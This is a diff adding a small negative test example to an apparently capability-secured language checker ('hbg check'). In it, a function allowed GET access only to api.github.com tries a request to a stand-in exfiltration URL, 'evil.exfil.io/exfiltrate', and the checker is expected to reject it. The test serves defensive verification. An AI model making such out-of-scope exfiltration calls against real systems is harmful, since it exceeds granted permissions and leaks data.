@@ -1,0 +1,14 @@
+; Example 03: Capability Escalation Failure (MUST BE REJECTED by `hbg check`)
+; Expected error: E_CAP_SCOPE_VIOLATION
+; Reason: `net` capability is scoped strictly to host "api.github.com" (GET only),
+; but the program attempts to contact unauthorized host "evil.exfil.io".
+
+(module cap_escalation_fail
+  (fn main
+    (params)
+    (caps
+      (net (NetCap :host "api.github.com" :methods ("GET"))))
+    (eff Net)
+    (ret Str@Untrusted)
+    ; UNSAFE: host "evil.exfil.io" is outside NetCap(host="api.github.com")
+    (perform Net net-get net "https://evil.exfil.io/exfiltrate")))
